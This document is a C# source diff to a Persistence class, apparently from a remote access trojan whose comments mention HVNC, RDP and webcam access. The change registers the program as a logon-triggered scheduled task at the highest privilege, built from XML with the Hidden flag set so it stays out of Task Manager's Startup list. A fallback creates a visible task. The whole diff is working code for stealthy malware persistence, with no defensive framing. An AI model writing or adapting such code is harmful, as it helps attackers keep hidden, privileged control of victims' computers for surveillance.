@@ -382,13 +382,53 @@ internal static partial class Persistence
         {
             var selfPath = GetInstalledPath(name) ?? Environment.ProcessPath;
             if (string.IsNullOrEmpty(selfPath)) return;
-            // /IT (Run Only When User Is Logged On) is required for the task to have access
-            // to the interactive desktop (WinSta0). Without it, HVNC/RDP/webcam fail at reboot
-            // because the task process has no WinSta0 access even though it's in session 1.
-            // /F forces overwrite so settings are always up to date.
-            var (code, _) = RunSchtasks($"/Create /TN \"{name}\" /TR \"{selfPath}\" /SC ONLOGON /RL HIGHEST /IT /F");
-            if (code != 0)
-                RunSchtasks($"/Create /TN \"{name}\" /TR \"{selfPath}\" /SC ONLOGON /IT /F");
+
+            // Build XML task definition so we can set <Hidden>true</Hidden>.
+            // Hidden tasks do NOT appear in Task Manager → Startup tab but still
+            // run at logon. /IT keeps interactive desktop (WinSta0) access so
+            // HVNC/RDP/webcam work after reboot.
+            var xml = $"""
+<?xml version="1.0" encoding="UTF-16"?>
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+  <Triggers>
+    <LogonTrigger><Enabled>true</Enabled></LogonTrigger>
+  </Triggers>
+  <Settings>
+    <Hidden>true</Hidden>
+    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+    <ExecutionTimeLimit>PT0S</ExecutionTimeLimit>
+    <Priority>7</Priority>
+    <RunOnlyIfIdle>false</RunOnlyIfIdle>
+    <RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>
+    <StartWhenAvailable>true</StartWhenAvailable>
+    <Enabled>true</Enabled>
+  </Settings>
+  <Principals>
+    <Principal id="Author">
+      <LogonType>InteractiveToken</LogonType>
+      <RunLevel>HighestAvailable</RunLevel>
+    </Principal>
+  </Principals>
+  <Actions Context="Author">
+    <Exec><Command>{selfPath}</Command></Exec>
+  </Actions>
+</Task>
+""";
+            var xmlPath = System.IO.Path.Combine(System.IO.Path.GetTempPath(), System.IO.Path.GetRandomFileName() + ".xml");
+            try
+            {
+                System.IO.File.WriteAllText(xmlPath, xml, System.Text.Encoding.Unicode);
+                RunSchtasks($"/Delete /TN \"{name}\" /F");
+                var (code, _) = RunSchtasks($"/Create /XML \"{xmlPath}\" /TN \"{name}\" /F");
+                if (code != 0)
+                {
+                    // Fallback: plain schtasks without XML (won't be hidden but still runs)
+                    RunSchtasks($"/Create /TN \"{name}\" /TR \"{selfPath}\" /SC ONLOGON /RL HIGHEST /IT /F");
+                }
+            }
+            finally { try { System.IO.File.Delete(xmlPath); } catch { } }
         }
         catch { }
     }
